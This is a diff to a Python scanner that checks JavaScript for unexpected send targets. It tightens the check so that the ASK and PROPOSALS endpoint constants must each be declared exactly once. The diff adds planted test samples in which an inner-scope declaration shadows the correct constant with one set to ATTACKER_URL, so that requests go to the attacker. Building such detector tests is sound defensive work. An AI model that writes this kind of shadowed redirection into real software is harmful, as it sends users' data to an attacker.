@@ -326,9 +326,17 @@ def scan(source: str) -> list[str]:
     for match in SEND.finditer(body):
         if not SEND_TARGET.fullmatch(match.group(1).strip()):
             found.append(f"send target: {match.group(0)!r}")
-    if re.search(r"\bASK\b", body) and ASK_CONSTANT not in flat:
+    # Exactly one declaration each (review finding T11 of #54): a second, shadowing one in
+    # an inner scope would pass a check for the right one alone.
+    declared = {
+        name: len(re.findall(rf"\b(?:const|let|var)\s+{name}\b", body))
+        for name in ("ASK", "PROPOSALS")
+    }
+    if re.search(r"\bASK\b", body) and (ASK_CONSTANT not in flat or declared["ASK"] != 1):
         found.append("ASK constant: not /api/ask")
-    if re.search(r"\bPROPOSALS\b", body) and PROPOSALS_CONSTANT not in flat:
+    if re.search(r"\bPROPOSALS\b", body) and (
+        PROPOSALS_CONSTANT not in flat or declared["PROPOSALS"] != 1
+    ):
         found.append("PROPOSALS constant: not /api/proposals")
     if re.search(r"\bproposalPath\b", body) and (
         PROPOSAL_PATH not in flat or PROPOSAL_ID_CONSTANT not in flat
@@ -442,6 +450,15 @@ PLANTED = [
     ("send target", 'send(PROPOSALS + "/x", "GET");'),
     ("ASK constant", f'const ASK = "{ATTACKER_URL}";\nsend(ASK, "POST");'),
     ("PROPOSALS constant", f'const PROPOSALS = "{ATTACKER_URL}";\nsend(PROPOSALS, "GET");'),
+    # The right constant, shadowed in an inner scope (review finding T11 of #54).
+    (
+        "PROPOSALS constant",
+        (
+            f'{PROPOSALS_CONSTANT}\nfunction f() {{ const PROPOSALS = "{ATTACKER_URL}";'
+            ' send(PROPOSALS, "GET"); }'
+        ),
+    ),
+    ("ASK constant", f'{ASK_CONSTANT}\n{{ let ASK = "{ATTACKER_URL}"; send(ASK, "POST"); }}'),
     (
         "proposalPath",
         (
